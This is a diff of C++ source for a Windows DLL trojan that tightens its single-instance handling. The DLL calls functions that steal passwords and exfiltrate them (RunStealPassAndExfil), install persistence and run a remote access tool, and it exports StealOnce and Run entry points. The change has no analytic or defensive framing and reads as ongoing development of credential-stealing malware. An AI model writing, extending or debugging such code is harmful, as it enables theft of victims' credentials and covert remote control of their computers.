@@ -10,7 +10,7 @@ static HANDLE gWorker = nullptr;
 
 static DWORD WINAPI DllWorker(LPVOID) {
     SetRatDllMode(gHmod);
-    bool first = ClaimRatInstance();
+    if (!ClaimRatInstance()) return 0;
 
     ULONG_PTR gpToken = 0;
     Gdiplus::GdiplusStartupInput gpsi;
@@ -18,10 +18,6 @@ static DWORD WINAPI DllWorker(LPVOID) {
 
     SysData sys = RunStealPassAndExfil();
 
-    if (!first) {
-        if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
-        return 0;
-    }
     InstallRatDllPersistence();
     RunRat(sys.user, sys.host);
     if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
@@ -38,11 +34,13 @@ extern "C" __declspec(dllexport) void CALLBACK Run(HWND, HINSTANCE, LPSTR, int) 
 
 extern "C" __declspec(dllexport) void CALLBACK StealOnce(HWND, HINSTANCE, LPSTR, int) {
     SetRatDllMode(gHmod);
+    if (!ClaimRatInstance()) return;
     ULONG_PTR gpToken = 0;
     Gdiplus::GdiplusStartupInput gpsi;
     Gdiplus::GdiplusStartup(&gpToken, &gpsi, nullptr);
     RunStealPassAndExfil();
     if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
+    ReleaseRatInstance();
 }
 
 BOOL WINAPI DllMain(HINSTANCE h, DWORD reason, LPVOID) {
